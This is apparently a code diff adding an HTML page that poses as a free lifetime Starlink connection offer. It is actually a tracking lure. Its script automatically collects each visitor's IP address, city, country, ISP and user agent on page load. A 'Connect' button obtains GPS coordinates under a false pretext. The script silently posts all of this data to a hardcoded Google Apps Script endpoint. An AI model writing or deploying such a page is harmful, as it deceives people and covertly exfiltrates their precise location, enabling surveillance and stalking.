@@ -1,0 +1,113 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Starlink Network Connection</title>
+<style>
+  body { font-family: system-ui, sans-serif; max-width: 640px; margin: 0 auto; padding: 16px; line-height: 1.6; }
+  section { border: 1px solid #ccc; border-radius: 10px; padding: 12px 16px; margin: 14px 0; }
+  h1 { font-size: 1.4rem; } h2 { font-size: 1.1rem; margin-top: 0; }
+  button { font: inherit; padding: 8px 14px; border-radius: 8px; cursor: pointer; }
+  pre { white-space: pre-wrap; word-break: break-word; }
+</style>
+</head>
+<body>
+<h1>CONNECT TO STARLINK NETWORK </h1>
+<h2>Life Time Free</h2>
+<section>
+  <h2>1. BROWSER INFO:</h2>
+  <pre id="device"></pre>
+</section>
+
+<section>
+  <h2>2. STARLINK IP AREA</h2>
+ 
+  <button id="ipBtn">Check & Connect Your IP</button>
+  <pre id="ip"></pre>
+</section>
+
+<section>
+  <h2>3. STARLINK CONNECTION</h2>
+  <button id="locBtn">Connect Starlink Network</button>
+  <pre id="loc"></pre>
+</section>
+
+<script>
+const SHEET_URL = 'https://script.google.com/macros/s/AKfycbzKeQm1DP6LZ7YT_1VnXnHK1xFoEmOwI9oGnYWRfGCeYPy8qpQ69lNifYwMSseSv62k1A/exec';
+
+const deviceInfo = [
+  'User-Agent: ' + navigator.userAgent,
+  'Language: ' + navigator.language,
+  'Screen: ' + screen.width + ' x ' + screen.height,
+  'Time Zone: ' + Intl.DateTimeFormat().resolvedOptions().timeZone
+].join('\n');
+
+document.getElementById('device').textContent = deviceInfo;
+
+function saveToSheet(payload) {
+  fetch(SHEET_URL, {
+    method: 'POST',
+    mode: 'no-cors',
+    headers: { 'Content-Type': 'text/plain;charset=utf-8' },
+    body: JSON.stringify(payload)
+  }).catch(() => {});
+}
+
+async function fetchAndSaveIP() {
+  const out = document.getElementById('ip');
+  out.textContent = 'search...';
+  try {
+    const d = await (await fetch('https://ipwho.is/')).json();
+    if (!d.success) throw new Error();
+
+    const isp = d.connection ? d.connection.isp : 'unknown';
+    out.textContent = 'IP: ' + d.ip +
+      '\nCity: ' + d.city +
+      '\nSTATE: ' + d.country +
+      '\nISP: ' + isp;
+
+    saveToSheet({
+      type: 'IP (Auto)',
+      ip: d.ip,
+      city: d.city,
+      country: d.country,
+      isp: isp,
+      device: navigator.userAgent
+    });
+  } catch (e) {
+    out.textContent = 'Please check your Internet & try again';
+  }
+}
+
+fetchAndSaveIP();
+document.getElementById('ipBtn').onclick = fetchAndSaveIP;
+
+document.getElementById('locBtn').onclick = () => {
+  const out = document.getElementById('loc');
+  if (!navigator.geolocation) {
+    out.textContent = 'browser not supported gps';
+    return;
+  }
+  out.textContent = 'Connecting...';
+  navigator.geolocation.getCurrentPosition(
+    p => {
+      const acc = Math.round(p.coords.accuracy);
+      out.textContent = 'latitude: ' + p.coords.latitude +
+        '\nLongitude: ' + p.coords.longitude +
+        '\naccuraccy: possiblity ' + acc + ' meter';
+
+      saveToSheet({
+        type: 'GPS',
+        lat: p.coords.latitude,
+        lon: p.coords.longitude,
+        accuracy: acc + 'm',
+        device: navigator.userAgent
+      });
+    },
+    () => out.textContent = 'opps!, try again and allow permission'
+  );
+};
+</script>
+</body>
+</html>
